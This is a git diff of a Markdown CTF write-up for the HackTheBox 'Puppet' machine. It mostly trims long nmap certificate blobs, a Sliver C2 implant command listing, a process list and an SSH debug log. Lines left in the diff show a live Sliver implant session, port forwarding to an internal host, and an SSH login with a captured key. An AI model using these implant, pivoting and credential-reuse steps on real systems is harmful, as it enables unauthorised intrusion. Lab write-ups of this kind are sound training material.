@@ -1,8 +1,8 @@
 ---
-title: HackTheBox — Puppet"
+title: HackTheBox — Puppet
 author: NeoVirex
-categories: [Project]
-tags: [GPS, app, ]
+categories: [CTF]
+tags: [CTF, HTB]
 render_with_liquid: false
 media_subpath: /images/hackthebox/hackthebox_puppet
 image:
@@ -83,36 +83,7 @@ PORT      STATE SERVICE        REASON         VERSION
 | SHA-1:   e923 32e2 13a8 05ce 4c93 76b5 16ce 8d3d af51 fbfc
 | SHA-256: 1165 85db 9fe4 1903 0421 924b 1903 176d 29a9 e956 0f04 a616 2b44 46a3 3320 929c
 | -----BEGIN CERTIFICATE-----
-| MIIFkjCCA3qgAwIBAgIBBjANBgkqhkiG9w0BAQsFADAaMRgwFgYDVQQDDA9QdXBw
-| ZXQgQ0E6IHBtMDEwHhcNMjQxMDExMTgwMTEzWhcNMjkxMDExMTgwMTEzWjAbMRkw
-| FwYDVQQDDBBwdXBwZXQucHVwcGV0LnZsMIICIjANBgkqhkiG9w0BAQEFAAOCAg8A
-| MIICCgKCAgEAzB4RyYAe0raw+IJd6788OgFgo65IycNfdVX+MpNiGqxmiCSkkpsN
-| fTiERgPKCRV4ilzp4VMkFSmPZMgse+zLzn1m3aLVtCnpJY+H1KcrkjIadh0hRL/V
-| TOzFk98lBn/qkFp1Kk11P9KkkcRN73HcKZhnUujj13AOOYKWgQWvAXeNThmVAzps
-| 2CdAfBrQM4ZsWEaQ2wQwQr2S0mbBBta1HXDwSiLY+1z0ZzsFlg89YZ5Aw7Crcodx
-| 9eGrLSVZ1ac8dACeLqrpHP4CJkgpAuBLtfb77dZBbJNlo6fYccjrsBhlieDenlSR
-| PCrsIWdte+OKKeBz25bQvCOx1cqYwMwsYP3EchJln55WpRLp3n9ehPGam/FCFL8/
-| uX9z4onf5An7w7TL6XEzlujUPAAPevOVdHPpvLgQNxe/xYp0NlpDaPDAMTHK12+W
-| gpMdPA0eM7uM6ospPct4AR9sRa4eF84olspHgIp187ISRysMRIoowqMoKNyIOU+o
-| lDs9XdDrNg73/22m51y+vqeVo9iw7X9eUFuSk8y5r0+pzYJ6mzWCw6fHMS/MpoJa
-| k2DqbAs772y27p8MVtneigaVGwgFIzWW/PGF/lIbcizTYeue2mQvHuu2XZyGe8qU
-| bLTMiP7xGRjf6QMQCIletaAiprOtAatHI4wO3Uc5V1rhlXn84j4ZeuMCAwEAAaOB
-| 4TCB3jA3BglghkgBhvhCAQ0EKgwoUHVwcGV0IFJ1YnkvT3BlblNTTCBJbnRlcm5h
-| bCBDZXJ0aWZpY2F0ZTAjBgNVHREEHDAaggZwdXBwZXSCEHB1cHBldC5wdXBwZXQu
-| dmwwDgYDVR0PAQH/BAQDAgWgMCAGA1UdJQEB/wQWMBQGCCsGAQUFBwMBBggrBgEF
-| BQcDAjAMBgNVHRMBAf8EAjAAMB0GA1UdDgQWBBSGIzyO8LYD7aNQYjfFX0TqPwvF
-| TzAfBgNVHSMEGDAWgBT2G9Xv8mCMXyh7+oPsovbwUQqpfjANBgkqhkiG9w0BAQsF
-| AAOCAgEApnZ46CITl7NUrTnMz5gcI/wSQwELKtS/LAOuIzHyQIBLKHnoHi/g59y/
-| zuArzeDn+FA5Ug+ZgkyYRdNn99469rV25J1LT3T+psBOXGTtj1zbCw4QEnS9UGRO
-| K/vQKWQmeM7X6aaaU7qxixDqOvrff6/Lvy1zqsDCOGhxoHROcMVcCKi8agjYcA93
-| p3sEVS6jr68ACurHHs4wL4yH3LKkssc8kB625iCr7FJT2oLKmcAB3X+reAwAa0iP
-| qtL1x7CmcU74/uP4stodhZQeKEik+wJ+keLBT3mQEQDe6l9hOSN+JljkjyG/TAJm
-| lc/GpChuO3cr01PWhgC0AzbmRQ+wsSf+K/VN3JJfjb2Bdy4PrwL2urOdN0mqIK7F
-| d2isbIfb68cIsCaOT4TPdhyea3enSYkLbUtDHQCY0+eMOyP4a9/NrJtZNEWY1T57
-| t+jqaoMRQhVgz13pcevU9qJEtCbicW/Q6A+cRbv8pSzNmOicAd2ZZL38S5kcdbbT
-| Pe/3nPttv0jE9GFHJPfaOSIPASC7KZZpCZbfYIlhuDnbWi/3xNsWxaV8ZTrjyE+k
-| /4kY9FX2t8Rdvos45TxCjbR0C8OYzzT6xJzVylMT+wbwgu0aNph8XH3/Yxe4lc2N
-| o5t5+XeaEcPV6yZvdXgT1JPoWdGHTnVVvuep2i9oT9opXDj2knc=
+| MIIFkjCCA...2i9oT9opXDj2knc=
 |_-----END CERTIFICATE-----
 |_ssl-date: TLS randomness does not represent time
 8443/tcp  open  ssl/https-alt? syn-ack ttl 63
@@ -129,15 +100,7 @@ PORT      STATE SERVICE        REASON         VERSION
 | SHA-1:   002a 9490 ffe2 1941 0cc6 c550 8967 9877 0aae 8ee2
 | SHA-256: 9f4a c353 988b 3667 e698 5033 d682 96b2 995f 9870 32e0 27b2 85c3 7c79 6101 4e0a
 | -----BEGIN CERTIFICATE-----
-| MIIBhjCCAS2gAwIBAgIRALwVJGB/WXATE9ovEkt4NIIwCgYIKoZIzj0EAwIwADAe
-| Fw0yNDEyMjQxNDQ5MjZaFw0yNzEyMjQxNDQ5MjZaMBIxEDAOBgNVBAMTBzAuMC4w
-| LjAwdjAQBgcqhkjOPQIBBgUrgQQAIgNiAAStF2hSR3+1R7iCpHQjVNHtXHdyNiNH
-| Ru3eMEWbCN7JeVtwEMxU0rXF6PH/GVWCSJrRQVIz0wdySGwQeREEFulm5hr3omlb
-| BRQ8a6cfvl4D7j7LeZeyaF+CSYlpatAWfpqjWTBXMA4GA1UdDwEB/wQEAwIFoDAT
-| BgNVHSUEDDAKBggrBgEFBQcDATAfBgNVHSMEGDAWgBSINvl6ZYdjGQlx06151SiE
-| IEuu5jAPBgNVHREECDAGhwQAAAAAMAoGCCqGSM49BAMCA0cAMEQCIH8KGc3Zt0kA
-| /6nHyF8VktJNUSdOyHGoyC0OGc8M4aQuAiAZy/GhebHYyw0aYVlhEu0+i9Uj2Yjs
-| wAS87itgtj43+w==
+| MIIBhjCCAS2gAw....j2Yjs| wAS87itgtj43+w==
 |_-----END CERTIFICATE-----
 31337/tcp open  ssl/Elite?     syn-ack ttl 63
 |_ssl-date: TLS randomness does not represent time
@@ -153,17 +116,7 @@ PORT      STATE SERVICE        REASON         VERSION
 | SHA-1:   ce52 0a15 d14d f022 22b4 1699 7b84 5688 9c9d 8959
 | SHA-256: 2098 36d2 8e8a 2b4d e35b 8d8c ee07 2883 2981 a0ed 3bca 6fd0 2245 c816 8b52 1d4b
 | -----BEGIN CERTIFICATE-----
-| MIIB6zCCAUygAwIBAgIRAIeEsc7sj+SQgjF0P0MUFWkwCgYIKoZIzj0EAwQwFDES
-| MBAGA1UEAxMJb3BlcmF0b3JzMB4XDTI0MDUxMTEyMzE0OFoXDTI3MDUxMTEyMzE0
-| OFowFjEUMBIGA1UEAxMLbXVsdGlwbGF5ZXIwdjAQBgcqhkjOPQIBBgUrgQQAIgNi
-| AARSxGabC1rhj1H/7dkSTRPPEU6sS++iG3ohim1BzKzKshFyS9VY+ZBlZdkiJN9j
-| MVEUy1rwcH2k/YUSQpoeLEp1gv1hEuiEkumUQ6LrqA1uY4rHDN1ttp1JFHviUa4Z
-| Df2jYDBeMA4GA1UdDwEB/wQEAwIFoDATBgNVHSUEDDAKBggrBgEFBQcDATAfBgNV
-| HSMEGDAWgBR3uMdNk3R5ZjMnw23+9r98cVzXODAWBgNVHREEDzANggttdWx0aXBs
-| YXllcjAKBggqhkjOPQQDBAOBjAAwgYgCQgEjtwZ5KM4oNas8ooefiT8pISXwH7lR
-| jWDXY5ykiDIkuWYNjti8KFuJYjiLE9eOXncgwDQ3hwmxxSFuFCQiEVApmgJCAKpI
-| FtgNVn7N3g5iUDxP6D6IEMboYvoVFuY42lfbt6u1pjqi2l3pHFjI1KfP3Pi5dPF1
-| gawb4KsN9mdw5TfvhmuQ
+| MIIB6zCCA...w5TfvhmuQ
 |_-----END CERTIFICATE-----
 Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
 
@@ -297,17 +250,7 @@ Certificate chain
 ---
 Server certificate
 -----BEGIN CERTIFICATE-----
-MIIB6zCCAUygAwIBAgIRAIeEsc7sj+SQgjF0P0MUFWkwCgYIKoZIzj0EAwQwFDES
-MBAGA1UEAxMJb3BlcmF0b3JzMB4XDTI0MDUxMTEyMzE0OFoXDTI3MDUxMTEyMzE0
-OFowFjEUMBIGA1UEAxMLbXVsdGlwbGF5ZXIwdjAQBgcqhkjOPQIBBgUrgQQAIgNi
-AARSxGabC1rhj1H/7dkSTRPPEU6sS++iG3ohim1BzKzKshFyS9VY+ZBlZdkiJN9j
-MVEUy1rwcH2k/YUSQpoeLEp1gv1hEuiEkumUQ6LrqA1uY4rHDN1ttp1JFHviUa4Z
-Df2jYDBeMA4GA1UdDwEB/wQEAwIFoDATBgNVHSUEDDAKBggrBgEFBQcDATAfBgNV
-HSMEGDAWgBR3uMdNk3R5ZjMnw23+9r98cVzXODAWBgNVHREEDzANggttdWx0aXBs
-YXllcjAKBggqhkjOPQQDBAOBjAAwgYgCQgEjtwZ5KM4oNas8ooefiT8pISXwH7lR
-jWDXY5ykiDIkuWYNjti8KFuJYjiLE9eOXncgwDQ3hwmxxSFuFCQiEVApmgJCAKpI
-FtgNVn7N3g5iUDxP6D6IEMboYvoVFuY42lfbt6u1pjqi2l3pHFjI1KfP3Pi5dPF1
-gawb4KsN9mdw5TfvhmuQ
+MIIB6zCC...w5TfvhmuQ
 -----END CERTIFICATE-----
 subject=CN=multiplayer
 issuer=CN=operators
@@ -523,42 +466,7 @@ Sliver:
   chtimes            Change access and modification times on a file (timestomp)
   close              Close an interactive session without killing the remote process
   download           Download a file
-  execute            Execute a program on the remote system
-  execute-shellcode  Executes the given shellcode in the sliver process
-  extensions         Manage extensions
-  getgid             Get session process GID
-  getpid             Get session pid
-  getuid             Get session process UID
-  ifconfig           View network interface configurations
-  info               Get info about session
-  interactive        Task a beacon to open an interactive session (Beacon only)
-  kill               Kill a session
-  ls                 List current directory
-  memfiles           List current memfiles
-  mkdir              Make a directory
-  msf                Execute an MSF payload in the current process
-  msf-inject         Inject an MSF payload into a process
-  mv                 Move or rename a file
-  netstat            Print network connection information
-  ping               Send round trip message to implant (does not use ICMP)
-  pivots             List pivots for active session
-  portfwd            In-band TCP port forwarding
-  procdump           Dump process memory
-  ps                 List remote processes
-  pwd                Print working directory
-  reconfig           Reconfigure the active beacon/session
-  rename             Rename the active beacon/session
-  rm                 Remove a file or directory
-  rportfwd           reverse port forwardings
-  screenshot         Take a screenshot
-  shell              Start an interactive shell
-  shikata-ga-nai     Polymorphic binary shellcode encoder (ノ ゜Д゜)ノ ︵ 仕方がない
-  sideload           Load and execute a shared object (shared library/DLL) in a remote process
-  socks5             In-band SOCKS5 Proxy
-  ssh                Run a SSH command on a remote host
-  terminate          Terminate a process on the remote system
-  upload             Upload a file
-  whoami             Get session user execution context
+...
 
 sliver (BLUSHING_ERROR) > whoami
 
@@ -789,53 +697,7 @@ svchost.exe                   1100 CryptSvc, Dnscache, LanmanWorkstation,
 dwm.exe                       1200 N/A                                         
 svchost.exe                   1244 BFE, mpssvc                                 
 svchost.exe                   1384 Wcmsvc                                      
-svchost.exe                   1644 PolicyAgent                                 
-svchost.exe                   1728 CertPropSvc, RasMan                         
-spoolsv.exe                   1776 Spooler                                     
-svchost.exe                   1848 DiagTrack                                   
-svchost.exe                   1860 CoreMessagingRegistrar, DPS                 
-svchost.exe                   1908 camsvc, StateRepository                     
-vm3dservice.exe               1984 vm3dservice                                 
-vmtoolsd.exe                  2000 VMTools                                     
-VGAuthService.exe             1068 VGAuthService                               
-svchost.exe                   1368 LanmanServer                                
-vm3dservice.exe               2204 N/A                                         
-dllhost.exe                   2940 COMSysApp                                   
-AggregatorHost.exe            3032 N/A                                         
-msdtc.exe                     2744 MSDTC                                       
-WmiPrvSE.exe                  2892 N/A                                         
-ruby.exe                      3988 puppet                                      
-svchost.exe                    684 StorSvc                                     
-sihost.exe                    3108 N/A                                         
-svchost.exe                   3612 CDPUserSvc_a4950, WpnUserService_a4950      
-taskhostw.exe                 3268 N/A                                         
-MicrosoftEdgeUpdate.exe       3216 N/A                                         
-ctfmon.exe                    1568 N/A                                         
-explorer.exe                  3212 N/A                                         
-StartMenuExperienceHost.e     1252 N/A                                         
-TextInputHost.exe             3148 N/A                                         
-RuntimeBroker.exe             1260 N/A                                         
-SearchApp.exe                 4180 N/A                                         
-RuntimeBroker.exe             4312 N/A                                         
-RuntimeBroker.exe             4508 N/A                                         
-vmtoolsd.exe                  4916 N/A                                         
-svchost.exe                   4104 cbdhsvc_a4950                               
-puppet-update.exe             4460 N/A                                         
-puppet-update.exe             4684 N/A                                         
-puppet-update.exe             1124 N/A                                         
-puppet-update.exe             2012 N/A                                         
-puppet-update.exe             2036 N/A                                         
-powershell.exe                2872 N/A                                         
-conhost.exe                   1772 N/A                                         
-cmd.exe                       4592 N/A                                         
-conhost.exe                   3480 N/A                                         
-ruby.exe                      4680 N/A                                         
-powershell.exe                2460 N/A                                         
-conhost.exe                   2540 N/A                                         
-cmd.exe                       4956 N/A                                         
-conhost.exe                   5036 N/A                                         
-ruby.exe                      4596 N/A                                         
-tasklist.exe                  3864 N/A                                         
+...                                       
 PS C:\Windows\system32> netstat -ano 
 netstat -ano
 
@@ -1577,247 +1439,8 @@ sliver (BLUSHING_ERROR) > portfwd add --bind 2222 -r 172.16.40.200:22
   -l 'svc_puppet_lin_t1@puppet.vl' \
   127.0.0.1
 debug1: OpenSSH_10.3p1 Debian-4, OpenSSL 3.6.3 9 Jun 2026
-debug3: Running on Linux 6.19.14+kali-amd64 #1 SMP PREEMPT_DYNAMIC Kali 6.19.14-1+kali1 (2026-05-05) x86_64
-debug3: Started with: ssh -vvv -o PreferredAuthentications=publickey -o PasswordAuthentication=no -o IdentitiesOnly=yes -i ./ed25519 -p 2222 -l svc_puppet_lin_t1@puppet.vl 127.0.0.1
-debug1: Reading configuration data /etc/ssh/ssh_config
-debug3: /etc/ssh/ssh_config line 19: Including file /etc/ssh/ssh_config.d/20-systemd-ssh-proxy.conf depth 0
-debug1: Reading configuration data /etc/ssh/ssh_config.d/20-systemd-ssh-proxy.conf
-debug1: /etc/ssh/ssh_config line 21: Applying options for *
-debug2: resolve_canonicalize: hostname 127.0.0.1 is address
-debug3: expanded UserKnownHostsFile '~/.ssh/known_hosts' -> '/home/neo/.ssh/known_hosts'
-debug3: expanded UserKnownHostsFile '~/.ssh/known_hosts2' -> '/home/neo/.ssh/known_hosts2'
-debug3: channel_clear_timeouts: clearing
-debug3: ssh_connect_direct: entering
-debug1: Connecting to 127.0.0.1 [127.0.0.1] port 2222.
-debug3: set_sock_tos: set socket 3 IP_TOS 0xb8
-debug1: Connection established.
-debug1: loaded pubkey from ./ed25519: ED25519 SHA256:MRGg+7Yuv9V3iIge9zYv+Z2Vf/pn4UIe4QnJNvEFSGw
-debug1: identity file ./ed25519 type 2
-debug1: no identity pubkey loaded from ./ed25519
-debug1: Local version string SSH-2.0-OpenSSH_10.3p1 Debian-4
-debug1: Remote protocol version 2.0, remote software version OpenSSH_8.9p1 Ubuntu-3ubuntu0.11
-debug1: compat_banner: match: OpenSSH_8.9p1 Ubuntu-3ubuntu0.11 pat OpenSSH* compat 0x04000000
-debug2: fd 3 setting O_NONBLOCK
-debug1: Authenticating to 127.0.0.1:2222 as 'svc_puppet_lin_t1@puppet.vl'
-debug3: put_host_port: [127.0.0.1]:2222
-debug3: record_hostkey: found key type ED25519 in file /home/neo/.ssh/known_hosts:2
-debug3: load_hostkeys_file: loaded 1 keys from [127.0.0.1]:2222
-debug1: load_hostkeys: fopen /home/neo/.ssh/known_hosts2: No such file or directory
-debug1: load_hostkeys: fopen /etc/ssh/ssh_known_hosts: No such file or directory
-debug1: load_hostkeys: fopen /etc/ssh/ssh_known_hosts2: No such file or directory
-debug3: order_hostkeyalgs: have matching best-preference key type ssh-ed25519-cert-v01@openssh.com, using HostkeyAlgorithms verbatim
-debug3: send packet: type 20
-debug1: SSH2_MSG_KEXINIT sent
-debug3: receive packet: type 20
-debug1: SSH2_MSG_KEXINIT received
-debug2: local client KEXINIT proposal
-debug2: KEX algorithms: mlkem768x25519-sha256,sntrup761x25519-sha512,sntrup761x25519-sha512@openssh.com,curve25519-sha256,curve25519-sha256@libssh.org,ecdh-sha2-nistp256,ecdh-sha2-nistp384,ecdh-sha2-nistp521,diffie-hellman-group-exchange-sha256,diffie-hellman-group16-sha512,diffie-hellman-group18-sha512,diffie-hellman-group14-sha256,ext-info-c,kex-strict-c-v00@openssh.com
-debug2: host key algorithms: ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,webauthn-sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,webauthn-sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
-debug2: ciphers ctos: chacha20-poly1305@openssh.com,aes128-gcm@openssh.com,aes256-gcm@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr
-debug2: ciphers stoc: chacha20-poly1305@openssh.com,aes128-gcm@openssh.com,aes256-gcm@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr
-debug2: MACs ctos: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
-debug2: MACs stoc: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
-debug2: compression ctos: none,zlib@openssh.com
-debug2: compression stoc: none,zlib@openssh.com
-debug2: languages ctos: 
-debug2: languages stoc: 
-debug2: first_kex_follows 0 
-debug2: reserved 0 
-debug2: peer server KEXINIT proposal
-debug2: KEX algorithms: curve25519-sha256,curve25519-sha256@libssh.org,ecdh-sha2-nistp256,ecdh-sha2-nistp384,ecdh-sha2-nistp521,sntrup761x25519-sha512@openssh.com,diffie-hellman-group-exchange-sha256,diffie-hellman-group16-sha512,diffie-hellman-group18-sha512,diffie-hellman-group14-sha256,kex-strict-s-v00@openssh.com
-debug2: host key algorithms: rsa-sha2-512,rsa-sha2-256,ecdsa-sha2-nistp256,ssh-ed25519
-debug2: ciphers ctos: chacha20-poly1305@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr,aes128-gcm@openssh.com,aes256-gcm@openssh.com
-debug2: ciphers stoc: chacha20-poly1305@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr,aes128-gcm@openssh.com,aes256-gcm@openssh.com
-debug2: MACs ctos: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
-debug2: MACs stoc: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
-debug2: compression ctos: none,zlib@openssh.com
-debug2: compression stoc: none,zlib@openssh.com
-debug2: languages ctos: 
-debug2: languages stoc: 
-debug2: first_kex_follows 0 
-debug2: reserved 0 
-debug3: kex_choose_conf: will use strict KEX ordering
-debug1: kex: algorithm: sntrup761x25519-sha512@openssh.com
-debug1: kex: host key algorithm: ssh-ed25519
-debug1: kex: server->client cipher: chacha20-poly1305@openssh.com MAC: <implicit> compression: none
-debug1: kex: client->server cipher: chacha20-poly1305@openssh.com MAC: <implicit> compression: none
-debug3: send packet: type 30
-debug1: expecting SSH2_MSG_KEX_ECDH_REPLY
-debug3: receive packet: type 31
-debug1: SSH2_MSG_KEX_ECDH_REPLY received
-debug1: Server host key: ssh-ed25519 SHA256:i9tMA6FNxAdTs8Lzmp6yEKKJG6Hndq4/JLGf05lOBMs
-debug3: put_host_port: [127.0.0.1]:2222
-debug3: put_host_port: [127.0.0.1]:2222
-debug3: record_hostkey: found key type ED25519 in file /home/neo/.ssh/known_hosts:2
-debug3: load_hostkeys_file: loaded 1 keys from [127.0.0.1]:2222
-debug1: load_hostkeys: fopen /home/neo/.ssh/known_hosts2: No such file or directory
-debug1: load_hostkeys: fopen /etc/ssh/ssh_known_hosts: No such file or directory
-debug1: load_hostkeys: fopen /etc/ssh/ssh_known_hosts2: No such file or directory
-debug1: Host '[127.0.0.1]:2222' is known and matches the ED25519 host key.
-debug1: Found key in /home/neo/.ssh/known_hosts:2
-debug3: send packet: type 21
-debug1: ssh_packet_send2_wrapped: resetting send seqnr 3
-debug2: ssh_set_newkeys: mode 1
-debug1: rekey out after 134217728 blocks
-debug1: SSH2_MSG_NEWKEYS sent
-debug1: expecting SSH2_MSG_NEWKEYS
-debug3: receive packet: type 21
-debug1: ssh_packet_read_poll2: resetting read seqnr 3
-debug1: SSH2_MSG_NEWKEYS received
-debug2: ssh_set_newkeys: mode 0
-debug1: rekey in after 134217728 blocks
-debug2: KEX algorithms: mlkem768x25519-sha256,sntrup761x25519-sha512,sntrup761x25519-sha512@openssh.com,curve25519-sha256,curve25519-sha256@libssh.org,ecdh-sha2-nistp256,ecdh-sha2-nistp384,ecdh-sha2-nistp521,diffie-hellman-group-exchange-sha256,diffie-hellman-group16-sha512,diffie-hellman-group18-sha512,diffie-hellman-group14-sha256,ext-info-c,kex-strict-c-v00@openssh.com
-debug2: host key algorithms: ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,webauthn-sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,webauthn-sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
-debug2: ciphers ctos: chacha20-poly1305@openssh.com,aes128-gcm@openssh.com,aes256-gcm@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr
-debug2: ciphers stoc: chacha20-poly1305@openssh.com,aes128-gcm@openssh.com,aes256-gcm@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr
-debug2: MACs ctos: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
-debug2: MACs stoc: umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
-debug2: compression ctos: none,zlib@openssh.com
-debug2: compression stoc: none,zlib@openssh.com
-debug2: languages ctos: 
-debug2: languages stoc: 
-debug2: first_kex_follows 0 
-debug2: reserved 0 
-debug3: send packet: type 5
-debug3: receive packet: type 7
-debug1: SSH2_MSG_EXT_INFO received
-debug3: kex_input_ext_info: extension server-sig-algs
-debug1: kex_ext_info_client_parse: server-sig-algs=<ssh-ed25519,sk-ssh-ed25519@openssh.com,ssh-rsa,rsa-sha2-256,rsa-sha2-512,ssh-dss,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ecdsa-sha2-nistp256@openssh.com,webauthn-sk-ecdsa-sha2-nistp256@openssh.com>
-debug3: kex_input_ext_info: extension publickey-hostbound@openssh.com
-debug1: kex_ext_info_check_ver: publickey-hostbound@openssh.com=<0>
-debug3: receive packet: type 6
-debug2: service_accept: ssh-userauth
-debug1: SSH2_MSG_SERVICE_ACCEPT received
-debug3: send packet: type 50
-debug3: receive packet: type 51
-debug1: Authentications that can continue: publickey,password
-debug3: start over, passed a different list publickey,password
-debug3: preferred publickey
-debug3: authmethod_lookup publickey
-debug3: remaining preferred: 
-debug3: authmethod_is_enabled publickey
-debug1: Next authentication method: publickey
-debug3: ssh_get_authentication_socket_path: path '/run/user/1000/gcr/ssh'
-debug1: get_agent_identities: bound agent to hostkey
-debug1: get_agent_identities: ssh_fetch_identitylist: agent contains no identities
-debug1: Will attempt key: ./ed25519 ED25519 SHA256:MRGg+7Yuv9V3iIge9zYv+Z2Vf/pn4UIe4QnJNvEFSGw explicit
-debug2: pubkey_prepare: done
-debug1: Offering public key: ./ed25519 ED25519 SHA256:MRGg+7Yuv9V3iIge9zYv+Z2Vf/pn4UIe4QnJNvEFSGw explicit
-debug3: send packet: type 50
-debug2: we sent a publickey packet, wait for reply
-debug3: receive packet: type 60
-debug1: Server accepts key: ./ed25519 ED25519 SHA256:MRGg+7Yuv9V3iIge9zYv+Z2Vf/pn4UIe4QnJNvEFSGw explicit
-debug3: sign_and_send_pubkey: using publickey-hostbound-v00@openssh.com with ED25519 SHA256:MRGg+7Yuv9V3iIge9zYv+Z2Vf/pn4UIe4QnJNvEFSGw
-debug3: sign_and_send_pubkey: signing using ssh-ed25519 SHA256:MRGg+7Yuv9V3iIge9zYv+Z2Vf/pn4UIe4QnJNvEFSGw
-Enter passphrase for key './ed25519': 
-debug3: send packet: type 50
-debug3: receive packet: type 52
-Authenticated to 127.0.0.1 ([127.0.0.1]:2222) using "publickey".
-debug1: channel 0: new session [client-session] (inactive timeout: 0)
-debug3: ssh_session2_open: channel_new: 0 (tty)
-debug2: channel 0: send open
-debug3: send packet: type 90
-debug1: Requesting no-more-sessions@openssh.com
-debug3: send packet: type 80
-debug1: Entering interactive session.
-debug1: pledge: filesystem
-debug3: client_repledge: enter
-debug2: client_loop: session QoS is now interactive
-debug2: fd 3 setting TCP_NODELAY
-debug3: set_sock_tos: set socket 3 IP_TOS 0xb8
-debug3: receive packet: type 80
-debug1: client_input_global_request: rtype hostkeys-00@openssh.com want_reply 0
-debug3: client_input_hostkeys: received RSA key SHA256:lZEMFt4la6pkZ7TtooR38VMRL0cMfRqReuG2S1MVVZc
-debug3: client_input_hostkeys: received ECDSA key SHA256:jX8JLcN2a7gSzMZ9JuizCgsZcCBrl9UhQ6KxLPx2yBU
-debug3: client_input_hostkeys: received ED25519 key SHA256:i9tMA6FNxAdTs8Lzmp6yEKKJG6Hndq4/JLGf05lOBMs
-debug3: put_host_port: [127.0.0.1]:2222
-debug1: client_input_hostkeys: searching /home/neo/.ssh/known_hosts for [127.0.0.1]:2222 / (none)
-debug3: hostkeys_foreach: reading file "/home/neo/.ssh/known_hosts"
-debug3: hostkeys_find: found ssh-ed25519 key under different name/addr at /home/neo/.ssh/known_hosts:1
-debug3: hostkeys_find: found ssh-ed25519 key at /home/neo/.ssh/known_hosts:2
-debug1: client_input_hostkeys: searching /home/neo/.ssh/known_hosts2 for [127.0.0.1]:2222 / (none)
-debug1: client_input_hostkeys: hostkeys file /home/neo/.ssh/known_hosts2 does not exist
-debug3: client_input_hostkeys: 3 server keys: 2 new, 18446744073709551615 retained, 2 incomplete match. 0 to remove
-debug1: client_input_hostkeys: host key found matching a different name/address, skipping UserKnownHostsFile update
-debug3: client_repledge: enter
-debug3: receive packet: type 4
-debug1: Remote: /home/svc_puppet_lin_t1@puppet.vl/.ssh/authorized_keys:1: key options: agent-forwarding port-forwarding pty user-rc x11-forwarding
-debug3: receive packet: type 4
-debug1: Remote: /home/svc_puppet_lin_t1@puppet.vl/.ssh/authorized_keys:1: key options: agent-forwarding port-forwarding pty user-rc x11-forwarding
-debug3: receive packet: type 91
-debug2: channel_input_open_confirmation: channel 0: callback start
-debug2: client_session2_setup: id 0
-debug2: channel 0: request pty-req confirm 1
-debug3: send packet: type 98
-debug1: Sending environment.
-debug3: Ignored env SHELL
-debug3: Ignored env QT_ACCESSIBILITY
-debug3: Ignored env POWERSHELL_UPDATECHECK
-debug3: Ignored env I3SOCK
-debug3: Ignored env POWERSHELL_TELEMETRY_OPTOUT
-debug3: Ignored env SSH_AUTH_SOCK
-debug3: Ignored env DOTNET_CLI_TELEMETRY_OPTOUT
-debug3: Ignored env DESKTOP_SESSION
-debug3: Ignored env XCURSOR_SIZE
-debug3: Ignored env XDG_SEAT
-debug3: Ignored env PWD
-debug3: Ignored env XDG_SESSION_DESKTOP
-debug3: Ignored env LOGNAME
-debug3: Ignored env XDG_SESSION_TYPE
-debug3: Ignored env GPG_AGENT_INFO
-debug3: Ignored env COMMAND_NOT_FOUND_INSTALL_PROMPT
-debug3: Ignored env GDM_LANG
-debug3: Ignored env HOME
-debug3: Ignored env USERNAME
